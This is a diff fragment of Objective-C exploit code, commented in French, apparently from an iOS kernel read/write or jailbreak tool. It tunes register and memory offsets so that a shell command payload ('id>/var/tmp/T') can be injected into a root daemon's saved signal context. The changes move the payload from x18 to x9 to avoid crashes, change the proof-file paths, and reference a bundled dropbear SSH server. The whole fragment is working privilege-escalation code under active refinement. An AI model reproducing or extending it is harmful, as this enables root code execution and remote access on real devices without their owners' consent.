@@ -2270,7 +2270,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             const char *cmdEnv = getenv("KRW_CMD");
             NSString *cmdPath = (cmdEnv && cmdEnv[0])
                 ? [NSString stringWithUTF8String:cmdEnv]
-                : (trampDlopen ? dylibCourt : @"/var/tmp/T");
+                : (trampDlopen ? dylibCourt : @"/var/mobile/T");
             // deux copies si la charge utile est courte : elles atterrissent en
             // ns+0 et ns+16, donc l'une est a coup sur a l'adresse passee dans
             // x0 (frameSP + 0x1c0).  Une seule copie si elle est longue (le
@@ -2291,7 +2291,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // v229 : la preuve va dans /private/var/tmp, que notifyd (root)
             // peut ecrire et que l'app peut verifier ; le conteneur de
             // l'app est refuse au bac a sable du daemon.
-            NSString *proofPath = @"/private/var/tmp/T";
+            NSString *proofPath = @"/private/var/mobile/T";
             NSString *bundlePath = [[NSBundle mainBundle] bundlePath];
             NSString *dropbearPath = [bundlePath
                 stringByAppendingPathComponent:@"dropbear"];
@@ -2968,9 +2968,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     // v243 : la fenetre x[18..28] du contexte sauvegarde
                     // atterrit en mcontext + 18*8 = frameSP + 0x130
                     // (mcontext est a frameSP + 0xa0, mesure du fork).
-                    // v244 : la fenetre x[18..28].  MESURE sur notre appareil (v175inj) :
-                    // mctx = frameSP + 0x90, donc x18 = frameSP + 0x120 (le fork, lui, a 0xa0).
-                    payloadAddr = frameSP + 0x120;
+                    // v256 : la charge va dans x9 (registre scratch), PAS x18
+                    // (registre JOP).  Apres sigreturn, x9 = poubelle (inoffensif)
+                    // et x18..x28 gardent leur valeur d'origine -> pas de crash.
+                    // mctx = frameSP + 0x90, x9 = mctx + 9*8 = frameSP + 0xD8.
+                    payloadAddr = frameSP + 0xD8;
                 } else {
                     [self writeRunLog:@"S42_REJET cadre invalide"];
                     canInject = NO;
@@ -3010,8 +3012,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             }
             uint64_t q0 = 0, q1 = 0;
             if (canInject && !trampSelftest) {
-                if (sR(bSaved + 0x98, &q0, 8) == KRWStatusOK) s42++;
-                if (sR(bSaved + 0xa0, &q1, 8) == KRWStatusOK) s42++;
+                if (sR(bSaved + 0x50, &q0, 8) == KRWStatusOK) s42++;
+                if (sR(bSaved + 0x58, &q1, 8) == KRWStatusOK) s42++;
                 // « id>/var/tmp/T » : q0 = 2f7261762f3e6469,
                 //                     q1 = 000000542f706d74
                 char exp[16];
@@ -3042,7 +3044,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             int nq = (int)((cmdLen + 1 + 7) / 8);
             if (trampExit) { nq = 0; nCopies = 0; }
             else if (trampSelftest) { nq = 2; nCopies = 1; }
-            else if (nq > 11) nq = 11;
+            else if (nq > 9) nq = 9;
             uint64_t payload[32];
             memset(payload, 0, sizeof(payload));
             for (int c = 0; c < nCopies; c++) {
@@ -3052,7 +3054,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             int wP = 0;
             if (canInject && total > 0) {
                 for (int k = 0; k < total; k++) {
-                    if (sW(bSaved + 0x98 + (uint64_t)k * 8,
+                    if (sW(bSaved + 0x50 + (uint64_t)k * 8,
                            payload[k]) == KRWStatusOK) {
                         wP++;
                     }
